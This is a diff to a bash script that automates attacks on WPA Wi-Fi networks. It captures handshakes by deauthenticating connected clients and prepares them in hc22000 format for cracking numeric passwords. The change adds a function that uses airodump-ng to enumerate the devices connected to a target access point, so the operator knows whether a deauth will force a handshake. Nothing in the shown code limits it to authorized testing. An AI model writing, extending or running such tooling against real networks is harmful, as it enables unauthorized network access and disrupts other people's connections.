@@ -12,6 +12,7 @@ set -Eeuo pipefail
 IFACE="${IFACE:-wlp1s0}"                 # base wireless interface
 OUT="${OUT:-$(cd "$(dirname "${BASH_SOURCE[1]:-$0}")" && pwd)}"  # output = the calling script's dir
 SCAN_SECS="${SCAN_SECS:-15}"             # network-scan duration
+CLIENT_SCAN_SECS="${CLIENT_SCAN_SECS:-10}" # client/station enumeration duration
 CAP_ROUNDS="${CAP_ROUNDS:-12}"           # handshake-capture attempts
 ROUND_SECS="${ROUND_SECS:-8}"            # seconds per capture round
 PWLEN_DEFAULT="${PWLEN_DEFAULT:-8}"      # default numeric password length
@@ -35,7 +36,8 @@ _expand_path() { local p="$1"; printf '%s' "${p/#\~/$HOME}"; }
 # ---- shared state -----------------------------------------------------------
 MON_IFACE="" ; DEAUTH_MON="" ; TMP="" ; SESSION="" ; PCAP="" ; HC22000=""
 BSSID="" ; CHANNEL="" ; ESSID="" ; SAFE_ESSID="" ; CAP=""
-declare -a PIDS=()
+CLIENT_COUNT=0
+declare -a PIDS=() ; declare -a CLIENTS=()
 
 log()  { printf '\n\033[1;36m[%s]\033[0m %s\n' "$(date +%H:%M:%S)" "$*"; }
 die()  { printf '\n\033[1;31mERROR:\033[0m %s\n' "$*" >&2; exit 1; }
@@ -111,6 +113,41 @@ scan_and_select() {
     CAP="$SESSION/${SAFE_ESSID}_handshake"
     HC22000="$SESSION/${SAFE_ESSID}_handshake.hc22000"
     rm -f "$CAP"-*.cap "$HC22000" 2>/dev/null || true   # clear stale files for this ESSID
+}
+
+# count_clients — short targeted scan that enumerates the stations currently
+# associated with the chosen AP, so you know whether a deauth has anything to
+# kick before you spend rounds on it.
+# Populates CLIENTS (station MACs) and CLIENT_COUNT.
+count_clients() {
+    local secs="${1:-$CLIENT_SCAN_SECS}" tmp csv
+    log "Counting devices connected to '$ESSID' ($BSSID, ch $CHANNEL) over ${secs}s..."
+    tmp="$(mktemp)"
+    sudo timeout "$secs" airodump-ng --bssid "$BSSID" --channel "$CHANNEL" \
+        --output-format csv --write "$tmp" "$MON_IFACE" >/dev/null 2>&1 || true
+    csv="$tmp-01.csv"
+    CLIENTS=() ; CLIENT_COUNT=0
+    if [[ -s "$csv" ]]; then
+        mapfile -t CLIENTS < <(awk -F',' -v bssid="$BSSID" '
+            f && NF >= 6 {
+                gsub(/^ +| +$/,"",$1); gsub(/^ +| +$/,"",$6)
+                if (toupper($6) == toupper(bssid) && $1 ~ /^([0-9A-Fa-f]{2}:){5}/)
+                    print $1
+            }
+            /Station MAC/ { f = 1 }
+        ' "$csv")
+    fi
+    rm -f "$tmp" "$tmp"-*.csv 2>/dev/null || true
+    CLIENT_COUNT="${#CLIENTS[@]}"
+
+    if [[ "$CLIENT_COUNT" -eq 0 ]]; then
+        log "No connected devices seen on '$ESSID' in ${secs}s."
+        log "A deauth can only force a handshake when a device is connected — with"
+        log "zero clients the capture rounds will almost certainly find nothing."
+    else
+        log "$CLIENT_COUNT device(s) connected to '$ESSID' ($BSSID):"
+        local c; for c in "${CLIENTS[@]}"; do printf '      \033[1;33m- %s\033[0m\n' "$c"; done
+    fi
 }
 
 # have_handshake <capfile> -> 0 if it holds usable EAPOL/PMKID for cracking.
